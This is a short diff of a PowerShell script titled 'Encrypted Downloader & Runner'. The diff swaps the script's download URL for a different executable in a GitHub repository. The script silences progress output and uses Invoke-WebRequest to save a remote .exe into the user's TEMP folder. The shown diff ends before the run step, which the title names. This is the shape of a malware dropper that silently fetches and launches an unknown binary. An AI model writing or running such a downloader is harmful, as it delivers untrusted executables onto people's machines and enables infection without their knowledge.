@@ -1,8 +1,8 @@
 # Encrypted Downloader & Runner
 $ProgressPreference = 'SilentlyContinue'
 
-$Url  = "https://github.com/1v07/1vvv/raw/refs/heads/main/Encrypted.exe"
-$File = "$env:TEMP\Encrypted.exe"
+$Url  = "https://raw.githubusercontent.com/1v07/1vvv/refs/heads/main/NO.exe"
+$File = "$env:TEMP\NO.exe"
 
 Invoke-WebRequest -Uri $Url -OutFile $File
 
